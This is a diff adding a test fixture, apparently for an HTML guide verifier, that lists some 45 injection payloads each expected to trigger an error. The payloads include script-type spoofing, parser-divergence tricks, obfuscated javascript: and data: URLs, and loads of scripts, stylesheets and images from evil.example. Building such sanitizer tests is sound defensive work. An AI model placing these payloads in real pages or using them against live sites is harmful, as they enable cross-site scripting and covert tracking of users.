@@ -1,0 +1,48 @@
+# One payload per line, injected before </body> of a freshly built guide: each MUST add >= 1 verifier error.
+# {TAB} is replaced by a tab character. Origin in brackets ([C1], [N4]... from informe/).
+# --- <script> type/id spoofing [C1, N1, N4]
+<script type="text/javascript;application/json" id="quiz-data">alert(1)</script>
+<script type="application/json" id="quiz-data">[]</script>
+<script data-type="application/json">eval(1)</script>
+<script title="x type=application/json">eval(1)</script>
+<script>eval("1")</script >
+<script>document.write('x')</script>
+<script src="https://evil.example/x.js"></script>
+# --- html.parser vs browser divergences (found in round 3)
+<script/>eval(1)</script>
+<svg><style><img src=//evil.example/f.png></style></svg>
+<noscript><p title="</noscript><img src=//evil.example/g.png>"></noscript>
+# --- embedding / navigation tags [R1]
+<object data="data:text/html,x"></object>
+<iframe src="about:blank"></iframe>
+<embed src="x.swf">
+<base href="https://evil.example/">
+<meta http-equiv="refresh" content="0;url=https://evil.example">
+# --- external assets, any quoting [N2, N4]
+<img src=https://evil.example/x.png>
+<img src="ht{TAB}tps://evil.example/j.png">
+<img src="\\evil.example\share\k.png">
+<img src="https:evil.example/l.png">
+<img srcset="https://evil.example/a.png 2x">
+<picture><source srcset="data:image/png;base64,AA 1x, https://evil.example/b.png 2x"></picture>
+<svg><image href="https://evil.example/c.png"/></svg>
+<svg><image xlink:href="//evil.example/c.png"/></svg>
+<svg><use href="https://evil.example/s.svg#x"/></svg>
+<link rel=stylesheet href=//evil.example/i.css>
+<video poster="https://evil.example/p.png"></video>
+<form action="https://evil.example"><button formaction="https://evil.example">x</button></form>
+# --- external CSS: comments, escapes, quotes, @import [R1, N2, N4]
+<div style="background:url(https://evil.example/t.png)"></div>
+<div style="background:url(' https://evil.example/e.png')"></div>
+<div style="background:url(\68ttps://evil.example/h.png)"></div>
+<div style="background-image:image-set('https://evil.example/m.png' 1x)"></div>
+<style>@import url(https://evil.example/a.css);</style >
+<style>body{background:url(/*c*/https://evil.example/d.png)}</style>
+<style>@import "local.css";</style>
+# --- script-capable URLs and handlers [R1, N2]
+<a href="javascript:alert(1)">x</a>
+<a href="jav&#x09;ascript:alert(1)">x</a>
+<a href="data:image/svg+xml,<svg onload=alert(1)>">x</a>
+<a href="data:text/html,<script>alert(1)</script>">x</a>
+<svg><a><animate attributeName="href" to="javascript:alert(1)"/></a></svg>
+<div onclick="x()">x</div>
